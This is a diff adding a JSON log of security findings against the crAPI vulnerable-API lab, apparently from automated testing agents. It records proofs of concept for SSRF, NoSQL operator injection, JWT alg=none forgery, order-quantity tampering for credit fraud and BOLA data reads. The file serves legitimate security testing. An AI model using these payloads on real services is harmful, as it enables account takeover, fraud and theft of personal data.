@@ -1,0 +1,58 @@
+[
+ {
+  "id": "28",
+  "vulnclass": "Server-Side Request Forgery (SSRF)",
+  "severity": "high",
+  "summary": "The `mechanic_api` field of POST /workshop/api/merchant/contact_mechanic is fetched server-side and the full response body is returned to the caller, yielding a full-read SSRF. It can reach internal-only services (e.g. https://crapi-identity:8080/...), bypass the gateway restriction that blocks /identity/api/v2/user/videos/convert_video to external clients, and trigger internal video conversion.",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"POST contact_mechanic mechanic_api=https://crapi-identity:8080/identity/api/v2/user/videos/convert_video?video_id=7 -> {\\\"response_from_mechanic_api\\\":{\\\"message\\\":\\\"Video conversion command executed.\\\",\\\"status\\\":200}}; and mechanic_api=http://HOST_GW:9809/... returned the internal 403 body verbatim.\"}",
+  "ts": "2026-12-08T22:12:06Z"
+ },
+ {
+  "id": "27",
+  "vulnclass": "NoSQL Injection",
+  "severity": "high",
+  "summary": "NoSQL operator injection in /community/api/v2/coupon/validate-coupon: the coupon_code body field is passed unsanitized into a MongoDB query, allowing $ne/$gt/$regex operator injection to bypass coupon lookup and dump/exfiltrate real coupon codes (e.g. TRAC075 worth $75), which are then redeemable in the shop.",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"POST coupon_code={\\\"$ne\\\":null} -> 200 {\\\"coupon_code\\\":\\\"TRAC075\\\",\\\"amount\\\":\\\"75\\\",...} (vs non-existent code returns {}), and shop apply_coupon with TRAC075 -> {\\\"credit\\\":10.0,\\\"message\\\":\\\"Coupon successfully applied!\\\"}\"}",
+  "ts": "2026-12-08T22:11:55Z"
+ },
+ {
+  "id": "25",
+  "vulnclass": "Mass Assignment / Business Logic (Price/Quantity Tampering)",
+  "severity": "high",
+  "summary": "PUT /workshop/api/shop/orders/{id} 存在批量赋值（mass assignment）：客户端可任意篡改订单的 quantity 字段（服务端未强制按原下单数量回填），而\"退货(returned)\"时退款金额按 quantity×product.price 计算并计入 available_credit，导致攻击者以极低成本(下一单 $10)无限刷高账户余额（越权提权级资金操纵）。同时该端点未校验订单归属（可改他人订单，见前置 BOLA）。",
+  "evidence": "{\"by\": \"work#3\", \"poc\": \"账号T2创建订单20(qty1,扣$10,credit 100→90)；随后 PUT /workshop/api/shop/orders/20 body {\\\"status\\\":\\\"returned\\\",\\\"quantity\\\":50} → 订单quantity变为50，credit 90→590（多出$500，实付仅$10）。二次复现订单21(qty1→10) credit 580→680。\"}",
+  "ts": "2026-12-08T22:10:17Z"
+ },
+ {
+  "id": "18",
+  "vulnclass": "Excessive Data Exposure / Information Disclosure",
+  "severity": "medium",
+  "summary": "crAPI 多个端点返回过度数据：社区帖子接口(列表与单条)对任意登录用户返回作者 PII(邮箱、vehicleid)，未做字段裁剪；视频转换端点 convert_video 在错误响应中回显内部服务地址 http://crapi-identity:8080（内部主机名+端口泄露）。",
+  "evidence": "{\"by\": \"work#1\", \"poc\": \"GET /community/api/v2/community/posts/recent → author.email=\\\"idora_1796767388@example.com\\\", author.vehicleid=\\\"\\\"; GET /identity/api/v2/user/videos/convert_video → {\\\"message\\\":\\\"...endpoint_url http://crapi-identity:8080/identity/api/v2/user/videos/convert_video\\\",\\\"status\\\":403}\"}",
+  "ts": "2026-12-08T22:05:45Z"
+ },
+ {
+  "id": "17",
+  "vulnclass": "BOLA / IDOR (Broken Object Level Authorization)",
+  "severity": "high",
+  "summary": "Mechanic report endpoint /workshop/api/mechanic/mechanic_report?report_id={id} is BOLA: any user reads any other user's report (VIN, owner email/phone, problem details).",
+  "evidence": "{\"by\": \"work#3\", \"poc\": \"GET /workshop/api/mechanic/mechanic_report?report_id=1 as user B returns owner email test@example.com / number 9876540001 -> HTTP 200.\"}",
+  "ts": "2026-12-08T22:05:40Z"
+ },
+ {
+  "id": "15",
+  "vulnclass": "Broken Authentication / JWT Signature Verification Bypass",
+  "severity": "critical",
+  "summary": "crAPI 身份服务的 JWT 签名完全未被校验：使用 alg=none（空签名）或任意伪造签名的 token 均被接受，可伪造任意用户（含 admin@example.com）身份访问受保护接口并读取其账户数据。",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"curl dashboard 带 alg=none 伪造 token -> 200 {\\\"id\\\":5,\\\"name\\\":\\\"Admin\\\",\\\"email\\\":\\\"admin@example.com\\\",...,\\\"available_credit\\\":100.0,\\\"role\\\":\\\"ROLE_ADMIN\\\"}；HS256 垃圾签名同样 200。\"}",
+  "ts": "2026-12-08T22:04:51Z"
+ },
+ {
+  "id": "13",
+  "vulnclass": "BOLA / IDOR (Broken Object Level Authorization)",
+  "severity": "high",
+  "summary": "Shop order endpoint /workshop/api/shop/orders/{id} lacks object-level authorization: user B can read user A's order (and its full payment record incl. card number/owner) by supplying A's numeric order id.",
+  "evidence": "{\"by\": \"work#3\", \"poc\": \"GET /workshop/api/shop/orders/6 as user B (id 9) returns user A's (id 8) order with payment card_number XXXXXXXXXXXX7258 / card_owner_name \\\"Alice A\\\" -> HTTP 200.\"}",
+  "ts": "2026-12-08T22:04:40Z"
+ }
+]
